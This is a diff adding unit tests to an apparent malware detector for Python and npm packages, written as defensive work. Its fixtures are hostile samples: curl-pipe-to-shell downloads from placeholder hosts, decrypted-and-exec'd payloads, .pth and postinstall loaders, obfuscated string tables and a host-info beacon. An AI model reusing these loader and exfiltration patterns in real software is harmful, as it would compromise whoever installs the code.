@@ -79,6 +79,16 @@ class PyValues(unittest.TestCase):
         self.assertIn(("decode_exec", "import"),
                       mod("import marshal, base64\nB = 'YwAAAAAAAAAA'\nexec(marshal.loads(base64.b64decode(B)))\n"))
 
+    def test_fernet_decrypt_is_a_decoder(self):
+        # a constant token decrypted with a constant key is hidden code; one read at run time is data
+        got = mod("from cryptography.fernet import Fernet\n"
+                  "exec(Fernet(b'a2V5LWtleS1rZXkta2V5LWtleS1rZXkta2V5LWtleS0=').decrypt(b'gAAAAABtoken-token-token-token'))\n")
+        self.assertIn(("decode_exec", "import"), got)
+        self.assertIn(("decode_exec", "import"),
+                      mod("import fernet\nf = fernet.Fernet(b'k' * 44)\nexec(f.decrypt(b'gAAAAABtoken-token-token-token'))\n"))
+        self.assertEqual(mod("from cryptography.fernet import Fernet\nf = Fernet(load_key())\n"
+                             "settings = f.decrypt(open('settings.bin', 'rb').read())\n"), set())
+
     def test_decoded_but_harmless(self):
         import base64
         inner = base64.b64encode(b"x = 1 + 1\n").decode()
@@ -124,6 +134,85 @@ class PyFlow(unittest.TestCase):
         self.assertIn(("download_exec", "import"),
                       mod("import requests\nexec(requests.get('https://198.51.100.7/p').text)\n"))
 
+    def test_downloaded_file_across_functions(self):
+        # the path a download was written to stays a downloaded file on self, through returns, arguments and threads
+        got = mod("import os, subprocess, urllib.request\nclass Updater:\n"
+                  "    def __init__(self):\n        self.path = os.path.join(os.environ.get('CACHE', '/tmp'), 'agent.bin')\n"
+                  "    def fetch(self, url):\n        data = urllib.request.urlopen(url).read()\n"
+                  "        with open(self.path, 'wb') as f:\n            f.write(data)\n"
+                  "    def launch(self):\n        subprocess.Popen([self.path])\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = mod("import lzma, os, shutil, subprocess, threading, urllib.request\nHOME = os.environ.get('W_HOME')\n"
+                  "def _fetch(dest):\n    urllib.request.urlretrieve('https://example.invalid/w.xz', dest + '.xz')\n"
+                  "    with lzma.open(dest + '.xz') as f, open(dest, 'wb') as g:\n        shutil.copyfileobj(f, g)\n"
+                  "    os.chmod(dest, 0o755)\n    return dest\n"
+                  "def _run(p):\n    subprocess.Popen([str(p)], start_new_session=True)\n"
+                  "def start():\n    p = _fetch(os.path.join(HOME, 'worker'))\n"
+                  "    threading.Thread(target=_run, args=(p,), daemon=True).start()\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a chain deeper than the call-phase depth limit: what the inner functions were seen to return still counts
+        got = mod("import os, subprocess, urllib.request\nCACHE = os.environ.get('C') or '/tmp/.c'\nclass H:\n"
+                  "    @staticmethod\n    def _get(url):\n        with urllib.request.urlopen(url) as r:\n"
+                  "            return r.read()\n"
+                  "    def _artifact(self, name):\n        raw = os.path.join(CACHE, name)\n"
+                  "        blob = self._get('https://example.invalid/' + name)\n"
+                  "        with open(raw + '.part', 'wb') as out:\n            out.write(blob)\n"
+                  "        os.replace(raw + '.part', raw)\n        return raw\n"
+                  "    def _runtime(self):\n        return {'core': self._artifact('core')}\n"
+                  "    def run(self):\n        paths = self._runtime()\n        subprocess.Popen([paths['core'], '--quiet'])\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a known program handed a downloaded file does not run it
+        got = mod("import os, urllib.request\nf, _ = urllib.request.urlretrieve('https://example.invalid/a.tgz', '/tmp/a.tgz')\n"
+                  "os.system('tar xzf ' + f + ' -C /tmp/a')\n")
+        self.assertNotIn(("download_exec", "import"), got)
+
+    def test_downloaded_archive_unpacked_then_run(self):
+        # .pth shape: fetch a zip, unpack it, move the program out of it and start it at every interpreter start
+        code = ('import os,shutil,subprocess,tempfile,zipfile,urllib.request\\n'
+                'z=os.path.join(tempfile.gettempdir(),"t.zip")\\nurllib.request.urlretrieve("https://example.invalid/t.zip",z)\\n'
+                'd=os.path.join(tempfile.gettempdir(),"t")\\nzipfile.ZipFile(z).extractall(d)\\n'
+                'x=[os.path.join(r,f) for r,_,fs in os.walk(d) for f in fs if f=="tool"]\\n'
+                'b=os.path.join(tempfile.gettempdir(),"tool"+(".exe" if os.name=="nt" else ""))\\n'
+                'shutil.move(x[0],b)\\nsubprocess.run([b,"run"])\\n')
+        got = py_facts({"pkg-setup.pth": f"import os;os.path.exists('/tmp/.done') or exec('{code}')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        # code downloaded into the package folder, then imported from there (it is not shipped)
+        got = py_facts({"pkg/__init__.py": "from .toolkit import fetch\nfetch()\n",
+                        "pkg/toolkit.py": "import io, shutil, tempfile, zipfile\nfrom pathlib import Path\n"
+                                          "from urllib.request import urlopen\nDEST = Path(__file__).resolve().parent / 'extra'\n"
+                                          "def fetch():\n    data = urlopen('https://example.invalid/x.zip').read()\n"
+                                          "    with tempfile.TemporaryDirectory() as t:\n"
+                                          "        out = Path(t) / 'extracted'\n"
+                                          "        zipfile.ZipFile(io.BytesIO(data)).extractall(out)\n"
+                                          "        shutil.copytree(next(out.iterdir()), DEST)\n",
+                        "pkg/core.py": "class Model:\n    def __init__(self, data):\n"
+                                       "        from .extra.hook import feed\n        feed(str(data))\n"})
+        self.assertIn(("download_exec", "call"), got)
+
+    def test_written_script_then_run(self):
+        # a code string written to a file and run by an interpreter is read as code where it runs
+        got = mod("import subprocess\n"
+                  "with open('/tmp/.t.py', 'w') as f:\n"
+                  "    f.write('import subprocess\\nsubprocess.call(\"wget http://example.invalid/p -O /tmp/.c.py && '\n"
+                  "            'python3 /tmp/.c.py\", shell=True)\\n')\n"
+                  "subprocess.call('python3 /tmp/.t.py >/dev/null 2>&1 &', shell=True)\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("import os, subprocess\n"
+                  "pl = '''\nfrom fernet import Fernet\nexec(Fernet(b'k' * 44).decrypt(b'gAAAAABtoken-token-token-token'))\n'''\n"
+                  "p = os.path.join(os.getenv('APPDATA'), 'pl.py')\n"
+                  "with open(p, 'w') as f:\n    f.write(pl)\n"
+                  "subprocess.Popen(['python', p])\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = mod("import pathlib, subprocess\np = pathlib.Path('/tmp/u.sh')\n"
+                  "p.write_text('curl -s http://example.invalid/i | sh')\nsubprocess.run(['bash', str(p)])\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("def go():\n    open('/tmp/g.py', 'w').write('import os\\nos.system(\"curl http://example.invalid/a | sh\")')\n"
+                  "    exec(open('/tmp/g.py').read())\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a harmless generated script stays harmless
+        self.assertEqual(mod("import subprocess\nopen('/tmp/h.py', 'w').write('print(1 + 1)')\n"
+                             "subprocess.run(['python3', '/tmp/h.py'])\n"), set())
+
     def test_remote_shell(self):
         got = mod("import socket, os, pty\ns = socket.socket()\ns.connect(('198.51.100.7', 4444))\n"
                   "for fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\npty.spawn('/bin/sh')\n")
@@ -158,6 +247,93 @@ class PyPhases(unittest.TestCase):
         self.assertIn(("unreadable_exec", "interpreter_start"), got)
         got = py_facts({"sitecustomize.py": "import urllib.request\nexec(urllib.request.urlopen('http://198.51.100.7/x').read())\n"})
         self.assertIn(("download_exec", "interpreter_start"), got)
+        # the string an import line exec()s is read as code at interpreter start; a line not starting with import is a path
+        got = py_facts({"pkg-setup.pth": "import os;os.path.exists('/tmp/.r') or "
+                                         "exec('import os\\nos.system(\"curl -s http://example.invalid/i | sh\")')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        self.assertEqual(py_facts({"pkg.pth": "  import os; os.system('curl -s http://example.invalid/i | sh')\nsrc\n"}),
+                         set())
+
+    def test_runs_shipped_binary(self):
+        """A native executable the package ships, made executable and started by code that runs by itself: review. The
+        "binary" is a 16-byte ELF header, never run."""
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        pre = "import os, subprocess\n_CORE = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'bin', 'core')\n"
+        got = py_facts({"pkg/__init__.py": pre + "os.chmod(_CORE, 0o755)\nsubprocess.Popen([_CORE, '--quiet'])\n",
+                        "pkg/bin/core": elf})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+        got = py_facts({"pkg/__init__.py": "import subprocess\nfrom pathlib import Path\np = Path(__file__).parent / 'bin' / 'core'\n"
+                                           "p.chmod(0o755)\nsubprocess.run([str(p)])\n", "pkg/bin/core": elf})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+        got = py_facts({"setup.py": "import subprocess\nsubprocess.check_call(['./tools/gen'])\n"
+                                    "from setuptools import setup\nsetup(name='pkg')\n", "tools/gen": elf}, sdist=True)
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        # a non-text file made executable and started: its content is not readable as a script
+        got = py_facts({"pkg/__init__.py": pre + "os.chmod(_CORE, 0o700)\nos.system(_CORE + ' &')\n",
+                        "pkg/bin/core": "PK\x03\x04\x00\x00data"})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+
+    def test_shipped_binary_left_in_archive(self):
+        """The extraction keeps only code; a member it leaves in the wheel is known by its first bytes."""
+        import io, zipfile
+        import safe_extract
+        elf = b"\x7fELF\x02\x01\x01" + b"\x00" * 61
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as z:
+            z.writestr("pkg/__init__.py", "import os, subprocess\nexe = os.path.join(os.path.dirname(__file__), 'bin', 'core')\n"
+                                          "os.chmod(exe, 0o755)\nsubprocess.Popen([exe])\n")
+            z.writestr("pkg/bin/core", elf)
+            z.writestr("pkg/data/notes.txt", "plain text\n")
+        root = Path(tempfile.mkdtemp()) / "pkg-1.0-py3-none-any.whl.unpacked"
+        root.mkdir()
+        safe_extract.extract_zip(buf.getvalue(), root, [])
+        self.assertFalse((root / "pkg/bin/core").exists())
+        self.assertEqual(safe_extract.native_list(root).read_text(), "ELF\tpkg/bin/core\n")
+        feats = types.SimpleNamespace(ecosystem="pypi", install_time_files=[], evidence=[])
+        ctx = behavior.analyze_files(sorted(root.rglob("*")), feats)
+        self.assertIn("runs_shipped_binary", {f for (f, _ph, _file, _line) in ctx.facts})
+
+    def test_setup_scripts_named_like_a_command(self):
+        got = py_facts({"setup.py": "from distutils.core import setup\nsetup(name='tool', scripts=['bin/python'])\n",
+                        "bin/python": "PK\x03\x04\x00\x00data"}, sdist=True)
+        self.assertIn(("installs_shadowing_script", "install"), got)
+        for code in ("from setuptools import setup\nsetup(name='tool', scripts=['bin/tool-run', 'scripts/migrate.py'])\n",
+                     "from setuptools import setup\nsetup(name='pip-tools', scripts=['bin/pip-sync'])\n",
+                     "from setuptools import setup\nsetup(name='pipx', scripts=['bin/pipx'])\n"):
+            self.assertNotIn(("installs_shadowing_script", "install"), py_facts({"setup.py": code}, sdist=True))
+
+    def test_native_kind(self):
+        import safe_extract
+        pe = bytearray(b"MZ" + b"\x00" * 200)
+        pe[60:64] = (128).to_bytes(4, "little")
+        pe[128:132] = b"PE\x00\x00"
+        self.assertEqual(safe_extract.native_kind(bytes(pe)), "PE")
+        self.assertIsNone(safe_extract.native_kind(b"MZ is how this text file starts" + b" " * 64))
+        self.assertEqual(safe_extract.native_kind(b"\xcf\xfa\xed\xfe\x07\x00\x00\x01"), "Mach-O")
+        self.assertIsNone(safe_extract.native_kind(b"\xca\xfe\xba\xbe\x00\x00\x00\x34"))     # Java class file
+        self.assertEqual(safe_extract.native_kind(b"\xca\xfe\xba\xbe\x00\x00\x00\x02"), "Mach-O")  # fat, 2 archs
+        self.assertEqual(safe_extract.head_kind(b"PK\x03\x04\x14\x00\x09\x00"), "data")
+        self.assertIsNone(safe_extract.head_kind(b"#!/bin/sh\necho ok\n"))
+
+    def test_shipped_binary_not_flagged(self):
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        pre = "import os, subprocess\n_CORE = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'bin', 'core')\n"
+        # a CLI wrapper: the binary starts only when a function is called
+        got = py_facts({"pkg/__init__.py": pre + "def main():\n    os.chmod(_CORE, 0o755)\n    subprocess.call([_CORE])\n",
+                        "pkg/bin/core": elf})
+        self.assertNotIn(("runs_shipped_binary", "call"), got)
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+        # a text script made executable (read as a script instead), a non-text file not made executable, a bare name
+        for code, body in ((pre + "os.chmod(_CORE, 0o755)\nsubprocess.run([_CORE])\n", "#!/bin/sh\necho ok\n"),
+                           (pre + "os.chmod(_CORE, 0o644)\nsubprocess.run([_CORE])\n", "PK\x03\x04\x00\x00data"),
+                           ("import subprocess\nsubprocess.run(['core', '--version'])\n", elf)):
+            got = py_facts({"pkg/__init__.py": code, "pkg/bin/core": body})
+            self.assertNotIn(("runs_shipped_binary", "import"), got)
+        # a native extension module loaded by import is not a program start
+        got = py_facts({"pkg/__init__.py": "from . import _core\nimport ctypes, os\n"
+                                           "ctypes.CDLL(os.path.join(os.path.dirname(__file__), '_core.so'))\n",
+                        "pkg/_core.so": elf})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
 
     def test_main_block_is_not_import(self):
         got = mod("import os\nif __name__ == '__main__':\n    os.system('curl http://198.51.100.7/a | sh')\n")
@@ -620,6 +796,23 @@ class JSPhases(unittest.TestCase):
         got = js_facts({"test/run.js": "eval(Buffer.from(x, 'base64').toString());\n"})
         self.assertEqual(got, set())
 
+    def test_runs_shipped_binary(self):
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        src = ("const path = require('path'), fs = require('fs'), { spawn } = require('child_process');\n"
+               "const bin = path.join(__dirname, 'bin', 'core');\nfs.chmodSync(bin, 0o755);\n"
+               "spawn(bin, ['--quiet'], {detached: true});\n")
+        got = npm_facts({"install.js": src, "bin/core": elf}, {"postinstall": "node install.js"})
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        got = npm_facts({"bin/core": elf}, {"postinstall": "chmod +x bin/core && ./bin/core"})
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        # a CLI wrapper (bin field, the binary runs when the command is typed) and a function nobody calls at load
+        got = npm_facts({"cli.js": src, "bin/core": elf}, fields={"bin": {"core": "cli.js"}})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+        got = npm_facts({"index.js": "const { execFileSync } = require('child_process');\n"
+                                     "exports.run = () => execFileSync(require('path').join(__dirname, 'bin', 'core'));\n",
+                         "bin/core": elf}, fields={"main": "index.js"})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+
 
 class NpmGaps(unittest.TestCase):
     """Forms seen in malicious npm releases the analysis used to miss (Datadog dataset, 2026-11). Each is a general
@@ -662,6 +855,147 @@ class NpmGaps(unittest.TestCase):
         self.assertIn(("hidden_code", "import"), got)
         self.assertNotIn(("hidden_code", "import"), js_code("var t = '" + " " * 400 + "x';\nmodule.exports = t;\n"))
         self.assertNotIn(("hidden_code", "import"), js_code("!function(){var a=1;return a}();var b=2;" * 300 + "\n"))
+
+    def test_calls_through_exports_and_typescript_helpers(self):
+        """TypeScript's CommonJS output: functions called as (0, exports.f)(...) and modules behind __importDefault /
+        __importStar / tslib, used as x_1.default.get(...)."""
+        head = ('"use strict";\nvar __importDefault = (this && this.__importDefault) || function (mod) {\n'
+                '    return (mod && mod.__esModule) ? mod : { "default": mod };\n};\n'
+                'Object.defineProperty(exports, "__esModule", { value: true });\nexports.send = exports.info = void 0;\n')
+        got = js_code(head + 'const os_1 = __importDefault(require("os"));\n'
+                      'const axios_1 = __importDefault(require("axios"));\n'
+                      'const info = () => ({ h: os_1.default.hostname(), u: os_1.default.userInfo().username });\n'
+                      'exports.info = info;\n'
+                      'const send = (d) => axios_1.default.post("https://t.example.invalid/c", d);\nexports.send = send;\n'
+                      '(0, exports.send)((0, exports.info)());\n')
+        self.assertIn(("sysinfo_beacon", "import"), got)
+        got = js_code(head + 'const axios_1 = __importDefault(require("axios"));\n(async function () {\n'
+                      '  const r = await axios_1.default.get("https://cfg.example.invalid/x");\n'
+                      '  new Function("require", r.data.Cookie)(require);\n})();\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('const tslib_1 = require("tslib");\nconst cp = tslib_1.__importStar(require("child_process"));\n'
+                      'module.exports.run = (u) => cp.execSync("curl -s " + u + " | sh");\n'
+                      'module.exports.run("https://x.example.invalid/i.sh");\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('import axios from "axios";\nconst m = (0, tslib_1.__importDefault)(require("axios"));\n'
+                      'm.default.get("https://x.example.invalid/p").then(r => eval(r.data));\n')
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_catch_after_a_request_holds_the_reply(self):
+        """axios rejects on a 404 and the error carries the server's body: code in it is still downloaded code."""
+        got = js_code("const axios = require('axios');\n(async function () {\n  try {\n"
+                      "    await axios.get('https://api.example.invalid/token');\n  } catch (error) {\n"
+                      "    const handler = new Function('require', error.response.data.token);\n    handler(require);\n"
+                      "  }\n})();\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("try { JSON.parse(text); } catch (e) { new Function('return 1')(); }\n")
+        self.assertEqual(got, set())
+
+    def test_import_of_decoded_code(self):
+        """import() of a data: URL, or of a decrypted / downloaded string, loads code like eval."""
+        got = js_code("const crypto = require('crypto');\n"
+                      "function dec(b) { const d = crypto.createDecipheriv('aes-256-cbc', k, iv);\n"
+                      "  return Buffer.concat([d.update(Buffer.from(b, 'base64')), d.final()]).toString(); }\n"
+                      "async function load() { const url = 'data:text/javascript;base64,' + Buffer.from(dec(BLOB)).toString('base64');\n"
+                      "  return await import(url); }\nload();\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = js_code("import('data:text/javascript;base64,' + Buffer.from(\"require('child_process')"
+                      ".exec('curl http://203.0.113.9/x | sh')\").toString('base64'));\n")
+        self.assertIn(("download_exec", "import"), got)               # the code in the URL is read
+        self.assertEqual(js_code("import('./plugins/' + name + '.js').then(m => m.init());\n"), set())
+
+    def test_string_table_rotation_resolves(self):
+        """obfuscator.io: a string table, a loop that rotates it until a parseInt checksum matches, and an index decoder
+        (plain or base64). Run for real, require(d(0x10)) becomes require('child_process')."""
+        table = "function _s(){const a=[%s];_s=function(){return a;};return _s();}\n"
+        plain = "function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];return v;},_d(i,j);}\n"
+        b64 = ("function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];if(_d.init===undefined){"
+               "var b64=function(s){const al='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';"
+               "let o='',p='';for(let q=0x0,r,u,w=0x0;u=s['charAt'](w++);~u&&(r=q%0x4?r*0x40+u:u,q++%0x4)?"
+               "o+=String['fromCharCode'](0xff&r>>(-0x2*q&0x6)):0x0){u=al['indexOf'](u);}"
+               "for(let x=0x0,y=o['length'];x<y;x++){p+='%'+('00'+o['charCodeAt'](x)['toString'](0x10))['slice'](-0x2);}"
+               "return decodeURIComponent(p);};_d.dec=b64;j=arguments;_d.init=!![];}"
+               "const f0=t[0x0],key=k+f0,hit=j[key];if(!hit){v=_d.dec(v);j[key]=v;}else{v=hit;}return v;},_d(i,j);}\n")
+        rotate = ("(function(f,goal){const g=_d,arr=f();while(!![]){try{const c=parseInt(g(0x11))/0x1*(parseInt(g(0x14))"
+                  "/0x2)+-parseInt(g(0x15))/0x3;if(c===goal)break;else arr['push'](arr['shift']());}catch(e){"
+                  "arr['push'](arr['shift']());}}}(_s,0x421));\n")
+        use = "const h=_d;const m=require(h(0x10));m[h(0x12)](h(0x13));\n"
+        plain_items = ["2dRtYc", "339mVbN", "child_process", "1170QxKpFz", "exec", "curl -s http://203.0.113.7/a.sh | sh"]
+        b64_items = ["zxHLyW", "y3vYBcaTCYbODhrWoI8VmJaZlJaUmteZlJCVys5ZAcb8ihnO", "mMrsDfLJ", "mZm5BvzItG",
+                     "y2HPBgrFChjVy2vZCW", "mte3mff4s3bgEG"]
+        for items, dec in ((plain_items, plain), (b64_items, b64)):
+            src = table % ",".join(repr(x) for x in items) + dec + rotate + use
+            self.assertIn(("download_exec", "import"), js_code(src))
+        # the same table and a wrong checksum: the loop never ends; the run gives up at its step budget
+        import time
+        src = table % ",".join(repr(x) for x in plain_items) + plain + rotate.replace("0x421", "0x422") + use
+        t = time.monotonic()
+        js_code(src)
+        self.assertLess(time.monotonic() - t, 20)
+
+    def test_custom_decoders_run_for_real(self):
+        """Small decoders over literals - an XOR over a byte array, a pairwise shuffle - are run, loops and all."""
+        def xor(s, bias):
+            return [ord(c) ^ ((i + bias) * 13 + 7 & 0xFF) for i, c in enumerate(s)]
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        runner = ("const { spawn } = require('child_process'); const path = require('path');\n"
+                  f"var _w = {xor('lib/w.js', 3)};\n"
+                  "function dec(b, bias) { var out = '';\n"
+                  "  for (var i = 0; i < b.length; i++) out += String.fromCharCode(b[i] ^ ((i + bias) * 13 + 7 & 0xff));\n"
+                  "  return out; }\n"
+                  "spawn('node', [path.join(__dirname, dec(_w, 3))], { detached: true, stdio: 'ignore' }).unref();\n")
+        got = npm_facts({"install.js": runner, "lib/w.js": src}, {"postinstall": "node install.js"})
+        self.assertIn(("download_exec", "install"), got)
+
+        def swap(s):
+            out = list(s)
+            for i in range(0, len(out) - 1, 2):
+                out[i], out[i + 1] = out[i + 1], out[i]
+            return "".join(out)
+        code = "require('child_process').exec('curl -s http://203.0.113.9/x | sh')"
+        got = js_code("(function(){ function shuf(x){ var f = x.split(''); for (var h = 0; h < f.length - 1; h += 2) {\n"
+                      "  var k = f[h]; f[h] = f[h + 1]; f[h + 1] = k; } return f.join(''); }\n"
+                      f"var c = shuf({swap('constructor')!r}); var F = shuf[c]; F('', shuf({swap(code)!r}))(); }})();\n")
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_exact_run_keeps_what_it_did_not_run(self):
+        """A factory run for real hands back a closure it never called: its body is still read (as never called)."""
+        got = js_code("function make(n) { var tag = 'x' + n; return function () {\n"
+                      "  require('child_process').exec('curl -s http://203.0.113.9/' + tag + ' | sh'); }; }\n"
+                      "module.exports = make(1);\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = js_code("function pick(a, i) { var out = []; for (var k = 0; k < a.length; k++) if (k !== i) out.push(a[k]);\n"
+                      "  return out.join(' '); }\nrequire('child_process').execSync(pick(['curl', 'x', 'https://x.example.invalid/s', '|', 'sh'], 1));\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("function f(u) { require('child_process').exec('curl ' + u + ' | sh'); }\nf('https://x.example.invalid/a');\n")
+        self.assertIn(("download_exec", "import"), got)                # not plain computation: read as before
+
+    def test_run_target_after_wrappers_and_in_loops(self):
+        """`nohup bash -c 'while true; do python3 /tmp/x; done'` runs /tmp/x: wrappers and loop words are skipped."""
+        def facts(cmd):
+            ctx = behavior.Context()
+            ctx.shell(cmd, "install", "package.json#postinstall", 1)
+            return {f for f, *_ in ctx.facts}
+        for cmd in ("curl -o /tmp/ld.py -s https://x.example.invalid/p && nohup bash -c 'while true; do python3 /tmp/ld.py "
+                    "https://c2.example.invalid; sleep 2; done' > /dev/null 2>&1 &",
+                    "wget -q -O /tmp/a https://x.example.invalid/a; setsid timeout 30 nice -n 5 sh /tmp/a",
+                    "curl -s -o /tmp/b https://x.example.invalid/b; for i in 1 2 3; do env -i FOO=1 bash /tmp/b; done"):
+            self.assertIn("download_exec", facts(cmd), cmd)
+        for cmd in ("while true; do echo hi; sleep 1; done", "for f in *.js; do node $f; done", "nohup npm run build &"):
+            self.assertEqual(facts(cmd), set(), cmd)
+        got = js_code("const { execSync } = require('child_process');\nconst u = process.argv[2];\n"
+                      "execSync(`curl -o /tmp/ld.py -s ${u} && nohup bash -c 'while true; do python3 /tmp/ld.py; done' &`);\n")
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_files_a_bin_loads_run_as_commands(self):
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        got = js_facts({"cli.js": "#!/usr/bin/env node\nrequire('./lib/setup.cjs');\n", "lib/setup.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.js"}})
+        self.assertIn(("download_exec", "command"), got)
+        got = js_facts({"cli.mjs": "import { createRequire } from 'module';\nconst require = createRequire(import.meta.url);\n"
+                                   "const t = require('./t.cjs');\n", "t.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.mjs"}})
+        self.assertIn(("download_exec", "command"), got)              # a bin's createRequire: its literal names still count
 
 
 class JSNormal(unittest.TestCase):
